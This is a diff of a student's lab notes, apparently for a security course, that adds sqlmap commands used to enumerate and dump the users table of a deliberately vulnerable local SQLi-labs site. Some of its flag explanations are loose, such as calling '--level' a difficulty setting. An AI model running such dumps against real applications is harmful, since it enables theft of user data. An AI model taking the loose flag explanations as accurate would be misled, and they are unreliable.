@@ -2,7 +2,7 @@
 
 You were exposed to basic SQL Injection in SEC260 - Web and Application Security.  It is a very common method of exploitation and deserves some consideration and review in this class.
 
-sudo php -S 127.0.0.1:8090 -t .
+**sudo php -S 127.0.0.1:8090 -t .**
 
 
 ## Preparation
@@ -48,9 +48,50 @@ Deliverable 7.  Figure out how to run sqlmap against the vulnerable uri:  http:/
 
 https://sqlmap.org/
 
-2. 
-Run it in the same directory 
+
+
+NOTES: 
+
+
+Run everything in the correct directory 
+
+/SEC335/mysql/sqli-labs-php7  > `sudo php -S 127.0.0.1:8090 -t .`
+
+/home/ina/SEC335/mysql/sqlmap-dev > `python sqlmap.py -u "http://127.0.0.1:8090/Less-1?id=1"`                                                                                                      
+
+Try 1:
+
+`python sqlmap.py -u http://127.0.0.1:8090/Less-1?id=1 -D security -T users --columns`
+
+<img width="264" height="173" alt="image" src="https://github.com/user-attachments/assets/4c6b8d7f-8dbc-4c07-b253-ec96a1004ba6" />
+
+Try 2:
+
+`python sqlmap.py -u "http://127.0.0.1:8090/Less-1?id=1" -p id -D security -T users --columns --dump --level=2 --risk=2`                                                                                                       
+
+-p id (forces sqlmap to focus tests on that parameter)
+
+-D security (focuses only on the database named "security")
+
+-T user (focuses only on the table named "users")
+
+--colums (lists column names for security.users.)
+
 
 ●    Run this using Medium Difficulty and Intermediate Enumeration.
+
+
+--level=2 (meduim difficulty)
+
+--risk=2 (intermediate enumeration)
+
 ●    Figure out how to dump the contents of the users table in the security database.
+
+--dump (extracts rows not just colum names)
+
+
 ●    Provide a screenshot showing the results of dumping the user's table.
+
+<img width="856" height="425" alt="image" src="https://github.com/user-attachments/assets/fff58180-d7bb-4cb7-9c52-556631ea849a" />
+
+
